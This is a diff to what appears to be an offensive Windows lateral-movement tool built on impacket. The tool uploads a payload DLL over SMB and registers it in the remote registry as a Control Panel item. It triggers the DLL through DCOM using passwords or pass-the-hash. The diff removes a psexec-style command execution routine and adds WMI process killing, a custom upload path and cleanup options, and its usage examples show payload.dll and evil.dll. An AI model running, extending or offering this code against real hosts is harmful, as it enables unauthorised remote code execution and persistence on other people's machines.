@@ -27,7 +27,7 @@ import threading
 import time
 
 from impacket import uuid
-from impacket.dcerpc.v5 import transport, rrp, scmr
+from impacket.dcerpc.v5 import transport, rrp
 from impacket.dcerpc.v5.dcomrt import DCOMConnection, DCOMCALL, IRemUnknown2
 from impacket.dcerpc.v5.dcom.oaut import string_to_bin
 from impacket.dcerpc.v5.dtypes import LPWSTR, DWORD, NULL
@@ -128,83 +128,19 @@ class CPLTrigger:
         dce.bind(rrp.MSRPC_UUID_RRP)
         return dce
 
-    def _exec_command(self, command):
-        """Execute command on target via SMB/SCM (like psexec)"""
-        try:
-            binding = f'ncacn_np:{self.target}[\\pipe\\svcctl]'
-            rpctransport = transport.DCERPCTransportFactory(binding)
-            rpctransport.set_credentials(self.username, self.password,
-                                         self.domain, self.lmhash, self.nthash)
-            dce = rpctransport.get_dce_rpc()
-            dce.connect()
-            dce.bind(scmr.MSRPC_UUID_SCMR)
-            
-            # Open SCM
-            resp = scmr.hROpenSCManagerW(dce)
-            scHandle = resp['lpScHandle']
-            
-            # Create a temporary service
-            svc_name = ''.join(random.choices(string.ascii_letters, k=8))
-            try:
-                resp = scmr.hRCreateServiceW(
-                    dce, scHandle, svc_name, svc_name,
-                    lpBinaryPathName=f'cmd.exe /c {command}',
-                    dwStartType=scmr.SERVICE_DEMAND_START
-                )
-                serviceHandle = resp['lpServiceHandle']
-            except Exception as e:
-                if 'ERROR_SERVICE_EXISTS' in str(e):
-                    resp = scmr.hROpenServiceW(dce, scHandle, svc_name)
-                    serviceHandle = resp['lpServiceHandle']
-                else:
-                    raise
-            
-            # Start service (runs command)
-            try:
-                scmr.hRStartServiceW(dce, serviceHandle)
-            except:
-                pass  # Expected to fail after command runs
-            
-            # Cleanup service
-            try:
-                scmr.hRDeleteService(dce, serviceHandle)
-            except:
-                pass
-            try:
-                scmr.hRCloseServiceHandle(dce, serviceHandle)
-            except:
-                pass
-            
-            scmr.hRCloseServiceHandle(dce, scHandle)
-            dce.disconnect()
-            return True
-            
-        except Exception as e:
-            logger.debug(f"[-] Exec command failed: {e}")
-            return False
-
-    def kill_dllhost(self):
+    def kill_dllhost_cpl(self):
         """
-        Kill dllhost.exe processes that might be holding the DLL.
-        Uses taskkill via remote command execution.
+        Kill only dllhost.exe processes associated with COpenControlPanel.
+        Uses WMI to find and terminate specific dllhost instances by their command line.
+        
+        COpenControlPanel dllhost has command line containing:
+        /Processid:{06622D85-6856-4460-8DE1-A81921B41C4B}
+        
+        Uses GetObject to get process instance, then calls Terminate method directly.
+        No cmd.exe/taskkill spawned - pure WMI method invocation.
         """
-        logger.info("[*] Terminating dllhost.exe processes...")
+        logger.info("[*] Finding COpenControlPanel dllhost.exe processes...")
         
-        # Kill all dllhost.exe processes (they will respawn as needed)
-        # Using /F to force, /IM for image name
-        cmd = 'taskkill /F /IM dllhost.exe'
-        
-        if self._exec_command(cmd):
-            logger.info("[+] Sent kill command for dllhost.exe")
-            time.sleep(2)  # Wait for processes to terminate
-            return True
-        else:
-            logger.warning("[!] Failed to kill dllhost.exe via service")
-            # Try WMI as fallback
-            return self._kill_dllhost_wmi()
-
-    def _kill_dllhost_wmi(self):
-        """Kill dllhost using WMI as fallback"""
         try:
             from impacket.dcerpc.v5.dcom import wmi
             from impacket.dcerpc.v5.dcomrt import DCOMConnection
@@ -226,37 +162,82 @@ class CPLTrigger:
             iWbemServices = iWbemLevel1Login.NTLMLogin('//./root/cimv2', NULL, NULL)
             iWbemLevel1Login.RemRelease()
             
-            # Execute process termination
-            win32Process, _ = iWbemServices.GetObject('Win32_Process')
+            # Query for dllhost processes
+            query = 'SELECT ProcessId, CommandLine FROM Win32_Process WHERE Name = "dllhost.exe"'
             
-            # Get all dllhost processes
-            result = iWbemServices.ExecQuery('SELECT ProcessId FROM Win32_Process WHERE Name = "dllhost.exe"')
+            iEnumWbemClassObject = iWbemServices.ExecQuery(query)
             
-            for item in result:
-                pid = item.ProcessId
-                logger.info(f"[*] Terminating dllhost.exe (PID: {pid})")
+            # Find COpenControlPanel dllhost PIDs
+            pids_to_kill = []
+            
+            while True:
                 try:
-                    # Call Terminate method
-                    process, _ = iWbemServices.GetObject(f'Win32_Process.Handle="{pid}"')
-                    process.Terminate(1)
-                except:
-                    pass
+                    pEnum = iEnumWbemClassObject.Next(0xffffffff, 1)
+                except Exception:
+                    break
+                    
+                if not pEnum:
+                    break
+                
+                record = pEnum[0]
+                
+                try:
+                    pid = record.ProcessId
+                    cmdline = str(record.CommandLine) if record.CommandLine else ''
+                    
+                    # Check for the CLSID in command line
+                    clsid_normalized = cmdline.upper().replace('{', '').replace('}', '').replace('-', '')
+                    
+                    if '06622D8568564460' in clsid_normalized or '06622D85' in cmdline.upper():
+                        logger.info(f"[*] Found COpenControlPanel dllhost.exe (PID: {pid})")
+                        pids_to_kill.append(pid)
+                    else:
+                        logger.debug(f"[*] Skipping dllhost.exe (PID: {pid}) - not COpenControlPanel")
+                        
+                except Exception as e:
+                    logger.debug(f"[!] Error processing dllhost: {e}")
+                    continue
+            
+            # Terminate each process using GetObject + Terminate method
+            killed_count = 0
+            for pid in pids_to_kill:
+                try:
+                    # Get the specific process instance by Handle (PID)
+                    obj_path = f'Win32_Process.Handle="{pid}"'
+                    processInstance, _ = iWbemServices.GetObject(obj_path)
+                    
+                    # Call Terminate method directly on the instance
+                    # This works because impacket dynamically creates the method
+                    processInstance.Terminate(1)
+                    
+                    logger.info(f"[+] Terminated dllhost.exe (PID: {pid})")
+                    killed_count += 1
+                except Exception as e:
+                    logger.warning(f"[!] Failed to terminate PID {pid}: {e}")
             
             dcom.disconnect()
-            time.sleep(2)
+            
+            if killed_count > 0:
+                logger.info(f"[+] Terminated {killed_count} COpenControlPanel dllhost process(es)")
+                time.sleep(2)  # Wait for processes to terminate
+            else:
+                logger.info("[*] No COpenControlPanel dllhost processes found")
+                
             return True
             
         except Exception as e:
-            logger.warning(f"[!] WMI kill failed: {e}")
+            logger.warning(f"[!] WMI query failed: {e}")
+            logger.warning("[!] You may need to manually terminate dllhost.exe holding the DLL")
             return False
 
-    def upload_dll(self, local_path, remote_name=None, use_hklm=False):
-        """
-        Upload DLL to target's System32 folder via SMB
+    def upload_dll(self, local_path, remote_name=None, upload_path=None, use_hklm=False):
+        r"""
+        Upload DLL to target via SMB
         
         Args:
             local_path: Local path to DLL file
             remote_name: Name for the DLL on target (default: based on hive)
+            upload_path: Custom upload directory (default: C:\Windows\System32)
             use_hklm: Whether using HKLM (affects default name)
             
         Returns:
@@ -275,9 +256,22 @@ class CPLTrigger:
         elif not remote_name.lower().endswith('.dll'):
             remote_name += '.dll'
         
-        # Put in System32
-        remote_path = f"C:\\Windows\\System32\\{remote_name}"
-        smb_path = f"Windows\\System32\\{remote_name}"
+        # Determine upload directory
+        if upload_path:
+            # Custom path specified
+            if upload_path.endswith('\\'):
+                upload_path = upload_path[:-1]
+            remote_path = f"{upload_path}\\{remote_name}"
+        else:
+            # Default to System32
+            remote_path = f"C:\\Windows\\System32\\{remote_name}"
+        
+        # Convert to SMB path
+        if remote_path.upper().startswith("C:\\"):
+            smb_path = remote_path[3:]  # Remove "C:\"
+        else:
+            smb_path = remote_path
+            remote_path = f"C:\\{smb_path}"
 
         logger.info(f"[*] Remote path: {remote_path}")
 
@@ -482,7 +476,7 @@ class CPLTrigger:
     def cleanup(self, registry=True, file=True, reg_name=None, file_path=None, use_hklm=None):
         """
         Cleanup registry entry and/or uploaded file.
-        Automatically kills dllhost.exe first to release file handle.
+        Kills only COpenControlPanel dllhost.exe to release file handle.
         
         Args:
             registry: Remove registry entry
@@ -493,9 +487,9 @@ class CPLTrigger:
         """
         logger.info("[*] Running cleanup...")
         
-        # First, kill dllhost.exe to release file handles
+        # First, kill COpenControlPanel dllhost.exe to release file handles
         if file:
-            self.kill_dllhost()
+            self.kill_dllhost_cpl()
         
         success = True
         if registry:
@@ -507,14 +501,15 @@ class CPLTrigger:
                 
         return success
 
-    def execute(self, dll_path=None, remote_name=None, reg_name=None, 
+    def execute(self, dll_path=None, remote_name=None, upload_path=None, reg_name=None, 
                 use_hklm=False, timeout=5, init=False):
-        """
+        r"""
         Full execution chain: upload DLL, register, trigger
         
         Args:
             dll_path: Local path to DLL file
-            remote_name: Name for DLL in System32 (default: based on hive)
+            remote_name: Name for DLL (default: based on hive)
+            upload_path: Custom upload directory (default: C:\Windows\System32)
             reg_name: Registry value name (default: based on hive)
             use_hklm: Use HKLM instead of HKCU
             timeout: Timeout for DCOM call in seconds
@@ -527,9 +522,9 @@ class CPLTrigger:
                 self.trigger(timeout=timeout)
                 time.sleep(1)
 
-            # Upload DLL to System32
+            # Upload DLL
             if dll_path:
-                remote_path = self.upload_dll(dll_path, remote_name, use_hklm)
+                remote_path = self.upload_dll(dll_path, remote_name, upload_path, use_hklm)
             else:
                 logger.error("[-] Must specify DLL file with -f")
                 return False
@@ -559,14 +554,15 @@ class CPLTrigger:
         """Just trigger (assumes DLL already registered)"""
         return self.trigger(timeout=timeout)
 
-    def cleanup_only(self, reg_name=None, file_path=None, use_hklm=False,
+    def cleanup_only(self, reg_name=None, clean_path=None, upload_path=None, use_hklm=False,
                      cleanup_registry=True, cleanup_file=True):
         """
         Standalone cleanup operation
         
         Args:
             reg_name: Registry value name to delete
-            file_path: File path to delete
+            clean_path: File path to delete (overrides default)
+            upload_path: Upload directory used (to construct default path)
             use_hklm: Use HKLM instead of HKCU
             cleanup_registry: Whether to cleanup registry
             cleanup_file: Whether to cleanup file
@@ -575,12 +571,19 @@ class CPLTrigger:
         if not reg_name:
             hive_key = 'hklm' if use_hklm else 'hkcu'
             reg_name = DEFAULT_REG_NAMES[hive_key]
-        if not file_path:
+            
+        if not clean_path:
             hive_key = 'hklm' if use_hklm else 'hkcu'
-            file_path = f"C:\\Windows\\System32\\{DEFAULT_DLL_NAMES[hive_key]}"
+            dll_name = DEFAULT_DLL_NAMES[hive_key]
+            if upload_path:
+                if upload_path.endswith('\\'):
+                    upload_path = upload_path[:-1]
+                clean_path = f"{upload_path}\\{dll_name}"
+            else:
+                clean_path = f"C:\\Windows\\System32\\{dll_name}"
             
         self.registry_name = reg_name
-        self.uploaded_path = file_path
+        self.uploaded_path = clean_path
         self.use_hklm = use_hklm
         
         return self.cleanup(
@@ -612,7 +615,7 @@ def main():
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog='''
 Examples:
-  # Basic execution (HKCU, default names)
+  # Basic execution (HKCU, default names, uploads to System32)
   %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' -f payload.dll
   
   # Use HKLM with default names
@@ -620,6 +623,9 @@ Examples:
   
   # Custom DLL name
   %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' -f payload.dll -n customsvc.dll
+  
+  # Custom upload path (not System32)
+  %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' -f payload.dll --upload-path 'C:\\ProgramData'
   
   # With NTLM hash (pass-the-hash)
   %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -H :NTHASH -f payload.dll
@@ -636,8 +642,8 @@ Examples:
   # Cleanup only (using default names)
   %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' --cleanup-only
   
-  # Cleanup only with custom names
-  %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' --cleanup-only --reg-name MyEntry --file-path 'C:\\Windows\\System32\\evil.dll'
+  # Cleanup only with custom path
+  %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' --cleanup-only --clean-path 'C:\\ProgramData\\evil.dll' --reg-name MyEntry
 '''
     )
     
@@ -653,8 +659,9 @@ Examples:
     # Optional arguments
     parser.add_argument('-d', '--domain', default='', help='Domain name')
     parser.add_argument('-f', '--file', help='Local DLL file to upload')
-    parser.add_argument('-n', '--name', help='Name for DLL in System32 (default: paboressvc.dll/diagsrvc.dll)')
+    parser.add_argument('-n', '--name', help='Name for DLL file (default: paboressvc.dll/diagsrvc.dll)')
     parser.add_argument('--reg-name', help='Registry value name (default: PrintAssistant/DiagnosticsService)')
+    parser.add_argument('--upload-path', help='Custom upload directory (default: C:\\Windows\\System32)')
     
     # Options
     options_group = parser.add_argument_group('Options')
@@ -677,7 +684,7 @@ Examples:
                                help='Cleanup registry entry only')
     cleanup_group.add_argument('--cleanup-file', action='store_true',
                                help='Cleanup uploaded file only')
-    cleanup_group.add_argument('--file-path', help='File path for cleanup (default: based on hive)')
+    cleanup_group.add_argument('--clean-path', help='File path to cleanup (overrides default)')
     
     # Other
     parser.add_argument('-v', '--verbose', action='store_true', help='Verbose output')
@@ -718,7 +725,8 @@ Examples:
                 
             success = trigger.cleanup_only(
                 reg_name=args.reg_name,
-                file_path=args.file_path,
+                clean_path=args.clean_path,
+                upload_path=args.upload_path,
                 use_hklm=args.hklm,
                 cleanup_registry=do_reg,
                 cleanup_file=do_file
@@ -733,6 +741,7 @@ Examples:
             success = trigger.execute(
                 dll_path=args.file,
                 remote_name=args.name,
+                upload_path=args.upload_path,
                 reg_name=args.reg_name,
                 use_hklm=args.hklm,
                 timeout=args.timeout,
